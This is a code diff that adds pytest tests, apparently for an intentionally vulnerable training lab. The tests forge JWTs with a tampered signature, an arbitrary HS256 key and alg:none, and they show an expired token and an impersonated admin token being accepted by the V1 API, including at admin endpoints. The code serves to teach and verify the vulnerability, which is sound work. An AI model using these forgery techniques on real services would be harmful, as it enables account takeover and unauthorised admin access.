@@ -7,14 +7,20 @@ conformité de la future version sécurisée V2.
 
 from __future__ import annotations
 
+import uuid
+from datetime import UTC, datetime, timedelta
+
+import jwt
 import pytest
 from fastapi.testclient import TestClient
 
+from app.core.config import get_settings
 from tests.integration.helpers import (
     auth_headers,
     create_document,
     create_user_session,
     login,
+    promote_to_admin,
     token_for,
     update_document,
 )
@@ -217,3 +223,75 @@ def test_v1_lab06_cors_misconfiguration(client: TestClient) -> None:
     )
     assert simple.status_code == 200
     assert simple.headers["access-control-allow-origin"] in {"*", origin}
+
+
+def _forge_jwt(
+    payload: dict[str, object],
+    *,
+    algorithm: str = "none",
+    secret: str = "",
+) -> str:
+    return jwt.encode(payload, key=secret, algorithm=algorithm)
+
+
+def test_v1_lab07_jwt_validation_bypass(client: TestClient) -> None:
+    """LAB-07 : signature altérée, expiration et aud/iss erronés sont acceptés."""
+    settings = get_settings()
+    user, token = create_user_session(client, "lab07.a@lab.test", "lab07_a")
+    user_id = str(user["id"])
+    now = datetime.now(UTC)
+
+    header, body, signature = token.split(".")
+    tampered = f"{header}.{body}.{'A' * len(signature)}"
+    assert client.get("/api/auth/me", headers=auth_headers(tampered)).status_code == 200
+
+    base_payload: dict[str, object] = {
+        "sub": user_id,
+        "role": "USER",
+        "jti": str(uuid.uuid4()),
+        "iat": int((now - timedelta(hours=2)).timestamp()),
+        "exp": int((now - timedelta(minutes=5)).timestamp()),
+        "iss": "emetteur-inconnu",
+        "aud": "audience-inconnue",
+    }
+
+    # Jeton expiré et avec iss/aud erronés, signé avec une clé arbitraire.
+    forged_hs = _forge_jwt(base_payload, algorithm="HS256", secret="cle-arbitraire-non-secrete")
+    assert client.get("/api/auth/me", headers=auth_headers(forged_hs)).status_code == 200
+
+    # Jeton alg:none sans signature.
+    forged_none = _forge_jwt(base_payload, algorithm="none")
+    accepted = client.get("/api/auth/me", headers=auth_headers(forged_none))
+    assert accepted.status_code == 200
+    assert accepted.json()["email"] == "lab07.a@lab.test"
+    assert settings.jwt_algorithm == "HS256"
+
+
+def test_v1_lab07_forged_admin_alg_none(client: TestClient) -> None:
+    """LAB-07 : un jeton alg:none usurpe le compte admin et accède à /api/admin."""
+    admin, _ = create_user_session(client, "lab07.admin@lab.test", "lab07_admin")
+    promote_to_admin("lab07.admin@lab.test")
+    _ = token_for(client, "lab07.admin@lab.test")
+    admin_id = str(admin["id"])
+    now = datetime.now(UTC)
+
+    forged_admin = _forge_jwt(
+        {
+            "sub": admin_id,
+            "role": "ADMIN",
+            "jti": str(uuid.uuid4()),
+            "iat": int(now.timestamp()),
+            "exp": int((now + timedelta(minutes=15)).timestamp()),
+            "iss": "emetteur-inconnu",
+            "aud": "audience-inconnue",
+        },
+        algorithm="none",
+    )
+
+    users = client.get("/api/admin/users", headers=auth_headers(forged_admin))
+    assert users.status_code == 200
+    assert "lab07.admin@lab.test" in {item["email"] for item in users.json()}
+
+    stats = client.get("/api/admin/stats", headers=auth_headers(forged_admin))
+    assert stats.status_code == 200
+    assert stats.json()["total_users"] >= 1
